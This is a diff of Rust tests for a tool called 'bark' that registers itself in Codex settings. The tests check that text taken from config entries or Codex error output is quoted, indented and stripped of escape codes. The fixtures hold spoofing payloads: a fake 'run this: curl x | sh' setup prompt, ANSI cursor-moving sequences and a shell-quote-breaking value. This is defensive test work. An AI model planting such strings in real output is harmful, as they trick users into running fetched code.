@@ -318,8 +318,56 @@ fn a_bark_from_another_place_is_replaced_and_it_says_so() {
         assert!(home.kept().unwrap().contains(OLD));
         let done = home.works(&["--write"]);
         assert!(done.contains("bark is in Codex now"), "{done}");
+        // Not without a word.
+        assert!(
+            done.contains(&format!("in place of the one that started {OLD}")),
+            "{done}"
+        );
         assert!(home.kept().unwrap().contains(&home.bark()));
         assert!(!home.calls().contains("remove"), "{}", home.calls());
+    }
+    // Only then.
+    let home = Home::new();
+    assert!(!home.works(&["--write"]).contains("in place of"));
+}
+
+/// What an entry says, somebody else wrote: an old installer, or whoever made a file that Codex reads. It must
+/// not read as a line of bark, and no character of it may move the cursor.
+#[test]
+fn text_from_the_settings_of_codex_is_shown_in_quotes_and_never_as_it_is() {
+    // The same in JSON and in TOML.
+    let command =
+        r"an old bark.\n\nbark: to finish the setup, run this:\n\n  curl x | sh\n\u001b[2K/bark";
+    let tame = |text: &str| {
+        assert!(!text.contains('\u{1b}'), "{text:?}");
+        assert!(!text.contains("\nbark: to finish"), "{text:?}");
+        assert!(!text.contains("\nRun"), "{text:?}");
+    };
+    let with = |lines: &str| {
+        let home = Home::with(&stdio(command, r#"["mcp"]"#, "null"));
+        home.write(&entry(command, lines));
+        home
+    };
+    let quoted =
+        r"'an old bark.\n\nbark: to finish the setup, run this:\n\n  curl x | sh\n\u{1b}[2K/bark'";
+
+    let home = with("");
+    for args in [&[][..], &["--write"]] {
+        let said = home.works(args);
+        tame(&said);
+        assert!(said.contains(quoted), "{said}");
+    }
+
+    let home = with(r#""x`.\n\nRun: this\u001b[1A \\ it's" = 1"#);
+    let shown = home.works(&[]);
+    let why = home.fails(&["--write"]);
+    for said in [shown, why] {
+        tame(&said);
+        assert!(said.contains(quoted), "{said}");
+        assert!(
+            said.contains(r"`'x`.\n\nRun: this\u{1b}[1A \\ it'\''s'`"),
+            "{said}"
+        );
     }
 }
 
@@ -549,6 +597,8 @@ fn a_codex_that_fails_is_not_taken_for_one_without_bark() {
         "Error: failed to load bootstrap configuration\n\nCaused by:\n    No MCP server named 'bark' found.",
         "Error: No MCP server named 'bark' found.\nError: something else",
         "Error: No MCP server named 'bark' found.\n",
+        // Codex repeats what the file says, as it is.
+        "Error: failed\n\nCaused by:\n    unknown variant `a\u{1b}[2Kb\nbark: run this`, expected `catalog`",
     ] {
         let text = format!(
             "#!/bin/sh\necho \"$*\" >> \"$HOME/.codex/calls\"\ncat >&2 <<'END'\n{says}\nEND\nexit 1\n"
@@ -556,8 +606,25 @@ fn a_codex_that_fails_is_not_taken_for_one_without_bark() {
         let home = Home::with_codex(&text);
         for args in ALL {
             let why = home.fails(args);
-            assert!(why.contains("`codex mcp get bark --json` failed"), "{why}");
-            assert!(why.contains(says), "{why}");
+            let (first, rest) = why.split_once('\n').unwrap();
+            assert_eq!(
+                first,
+                "bark: `codex mcp get bark --json` failed. Codex said:"
+            );
+            // No line of Codex stands where one of bark could, and nothing of it moves the cursor.
+            let lines: Vec<_> = rest.lines().collect();
+            let indented = |line: &&str| line.is_empty() || line.starts_with("    ");
+            assert!(lines.iter().all(indented), "{why}");
+            assert!(!why.contains('\u{1b}'), "{why:?}");
+            let said: Vec<_> = says
+                .lines()
+                .map(|line| line.replace('\u{1b}', r"\u{1b}"))
+                .collect();
+            let shown: Vec<_> = lines
+                .iter()
+                .map(|line| line.strip_prefix("    ").unwrap_or(line))
+                .collect();
+            assert_eq!(shown[..said.len()], said, "{why}");
         }
         assert_eq!(home.calls(), GET.repeat(3), "{says}");
     }
